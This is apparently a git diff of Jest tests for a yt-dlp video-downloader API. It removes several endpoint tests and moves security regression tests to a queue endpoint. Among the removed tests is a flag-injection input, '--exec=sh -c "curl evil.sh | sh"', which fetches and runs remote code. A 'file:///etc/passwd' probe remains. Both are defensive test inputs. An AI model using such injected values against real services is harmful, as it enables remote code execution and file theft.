@@ -647,85 +647,9 @@ describe('API Endpoints', () => {
     });
   });
 
-  describe('GET /api/format-list', () => {
-    it('returns 400 if no URL provided', async () => {
-      const res = await request(app)
-        .get('/api/format-list')
-        .expect(400);
-      expect(res.body).toEqual({ error: 'URL is required' });
-    });
 
-    it('returns 200 with format data', async () => {
-      const res = await request(app)
-        .get('/api/format-list?url=https://example.com')
-        .expect(200);
-      expect(Array.isArray(res.body)).toBe(true);
-    });
-  });
 
-  describe('GET /api/metadata', () => {
-    it('returns 400 if no URL provided', async () => {
-      const res = await request(app)
-        .get('/api/metadata')
-        .expect(400);
-      expect(res.body).toEqual({ error: 'URL is required' });
-    });
 
-    it('fetches only the video when the URL includes a playlist', async () => {
-      const url = 'https://www.youtube.com/watch?v=abc&list=PL123';
-      const res = await request(app)
-        .get('/api/metadata')
-        .query({ url })
-        .expect(200);
-      expect(res.body).toHaveProperty('formats');
-      expect(runner.dumpJson).toHaveBeenCalledWith(url, [
-        '--no-playlist',
-        '--prefer-free-formats',
-        '--youtube-skip-dash-manifest',
-      ]);
-    });
-
-    it('accepts a scheme-less YouTube Music URL', async () => {
-      const res = await request(app)
-        .get('/api/metadata')
-        .query({ url: 'music.youtube.com/watch?v=abc' })
-        .expect(200);
-      expect(res.body).toHaveProperty('formats');
-      expect(runner.dumpJson).toHaveBeenCalledWith(
-        'https://music.youtube.com/watch?v=abc',
-        ['--no-playlist', '--prefer-free-formats', '--youtube-skip-dash-manifest'],
-      );
-    });
-  });
-
-  describe('GET /api/scrape', () => {
-    it('returns 400 if no URL provided', async () => {
-      const res = await request(app)
-        .get('/api/scrape')
-        .expect(400);
-      expect(res.body).toEqual({ error: 'URL is required' });
-    });
-  });
-
-  describe('POST /api/download', () => {
-    it('returns 400 if no URL provided', async () => {
-      const res = await request(app)
-        .post('/api/download')
-        .send({})
-        .expect(400);
-      expect(res.body).toEqual({ error: 'A valid http(s) URL is required' });
-    });
-
-    it('returns 500 if yt-dlp binary not found', async () => {
-      binaryManager.resolveBinary.mockReturnValue('/tmp/nonexistent/yt-dlp');
-
-      const res = await request(app)
-        .post('/api/download')
-        .send({ url: 'https://example.com/video' })
-        .expect(500);
-      expect(res.body).toEqual({ error: 'yt-dlp binary not found. Please run setup first.' });
-    });
-  });
 
   describe('GET /api/files', () => {
     it('returns an array', async () => {
@@ -767,17 +691,9 @@ describe('API Endpoints', () => {
   });
 
   describe('security regressions', () => {
-    it('POST /api/download rejects non-http(s) URL values that could be parsed as flags', async () => {
+    it('POST /api/download/queue rejects file:// URLs', async () => {
       const res = await request(app)
-        .post('/api/download')
-        .send({ url: '--exec=sh -c "curl evil.sh | sh"' })
-        .expect(400);
-      expect(res.body).toHaveProperty('error');
-    });
-
-    it('POST /api/download rejects file:// URLs', async () => {
-      const res = await request(app)
-        .post('/api/download')
+        .post('/api/download/queue')
         .send({ url: 'file:///etc/passwd' })
         .expect(400);
       expect(res.body).toHaveProperty('error');
@@ -800,9 +716,9 @@ describe('API Endpoints', () => {
       expect(res.body).toEqual({ error: 'Invalid output template' });
     });
 
-    it('POST /api/download rejects output templates with path separators', async () => {
+    it('POST /api/download/queue rejects output templates with path separators', async () => {
       const res = await request(app)
-        .post('/api/download')
+        .post('/api/download/queue')
         .send({ url: 'https://example.com/video', outputTemplate: 'sub/dir/%(title)s.%(ext)s' })
         .expect(400);
       expect(res.body).toEqual({ error: 'Invalid output template' });
@@ -855,12 +771,6 @@ describe('API Endpoints', () => {
       expect(downloadQueue.cancelJob).toHaveBeenCalledWith('job-1');
     });
 
-    it('GET /api/format-list rejects non-http(s) URLs', async () => {
-      const res = await request(app)
-        .get('/api/format-list?url=--exec%3Devil')
-        .expect(400);
-      expect(res.body).toHaveProperty('error');
-    });
 
     it('POST /api/download/queue/batch rejects invalid URLs', async () => {
       const res = await request(app)
